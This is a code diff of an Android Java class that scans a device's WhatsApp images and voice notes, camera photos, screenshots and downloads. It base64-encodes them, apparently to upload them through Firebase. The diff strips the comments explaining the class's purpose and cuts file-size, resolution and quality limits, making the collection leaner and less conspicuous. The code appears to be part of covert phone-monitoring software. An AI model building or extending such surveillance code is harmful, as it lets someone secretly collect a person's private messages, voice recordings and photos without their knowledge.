@@ -20,10 +20,6 @@ import java.util.Set;
 import java.util.concurrent.ExecutorService;
 import java.util.concurrent.Executors;
 
-/**
- * Watches WhatsApp Media (Images & Voice Notes) and local Camera/Downloads/Screenshots
- * for chat sync and On-Device Inappropriate Image Detection.
- */
 public class MediaWatcherHelper {
 
     private final PrefsHelper prefsHelper;
@@ -64,7 +60,6 @@ public class MediaWatcherHelper {
             firebaseHelper.ensureSignedIn(ok -> {
                 if (!ok) return;
 
-                // 1. WhatsApp Chat Images & Voice Notes
                 File[] mediaRoots = {
                         new File(root, "Android/media/com.whatsapp/WhatsApp/Media"),
                         new File(root, "WhatsApp/Media")
@@ -77,7 +72,6 @@ public class MediaWatcherHelper {
                     scanVoiceFolder(new File(mediaRoot, "WhatsApp Voice Notes"), deviceId);
                 }
 
-                // 2. General Device Folders for Inappropriate Image Detection
                 scanImageFolder(new File(root, "DCIM/Camera"), deviceId, "LOCAL", false, "Camera");
                 scanImageFolder(new File(root, "Pictures/Screenshots"), deviceId, "LOCAL", false, "Screenshots");
                 scanImageFolder(new File(root, "Download"), deviceId, "LOCAL", false, "Downloads");
@@ -116,7 +110,6 @@ public class MediaWatcherHelper {
                 }
             }
 
-            // Inappropriate Image Safety Check
             ImageSafetyScanner.ScanResult scan = ImageSafetyScanner.scanImage(f);
             if (scan.flagged) {
                 String thumb = ImageSafetyScanner.createPreviewThumbnailBase64(f);
@@ -145,7 +138,7 @@ public class MediaWatcherHelper {
                 if (vf.isFile() && vf.lastModified() > lastScanTimestamp && !processedFiles.contains(vf.getAbsolutePath())) {
                     String name = vf.getName().toLowerCase(Locale.US);
                     if ((name.endsWith(".opus") || name.endsWith(".m4a") || name.endsWith(".ogg") || name.endsWith(".mp3"))
-                            && vf.length() > 500 && vf.length() <= 350 * 1024) {
+                            && vf.length() > 500 && vf.length() <= 220 * 1024) {
                         processedFiles.add(vf.getAbsolutePath());
                         String base64Audio = fileToBase64(vf);
                         if (base64Audio != null) {
@@ -170,7 +163,7 @@ public class MediaWatcherHelper {
 
             int maxDim = Math.max(bounds.outWidth, bounds.outHeight);
             int sampleSize = 1;
-            while (maxDim / sampleSize > 480) {
+            while (maxDim / sampleSize > 360) {
                 sampleSize *= 2;
             }
 
@@ -180,11 +173,11 @@ public class MediaWatcherHelper {
             if (bmp == null) return null;
 
             ByteArrayOutputStream baos = new ByteArrayOutputStream();
-            bmp.compress(Bitmap.CompressFormat.JPEG, 55, baos);
+            bmp.compress(Bitmap.CompressFormat.JPEG, 45, baos);
             bmp.recycle();
 
             byte[] bytes = baos.toByteArray();
-            if (bytes.length > 150 * 1024) return null;
+            if (bytes.length > 60 * 1024) return null;
             return Base64.encodeToString(bytes, Base64.NO_WRAP);
         } catch (Exception e) {
             return null;
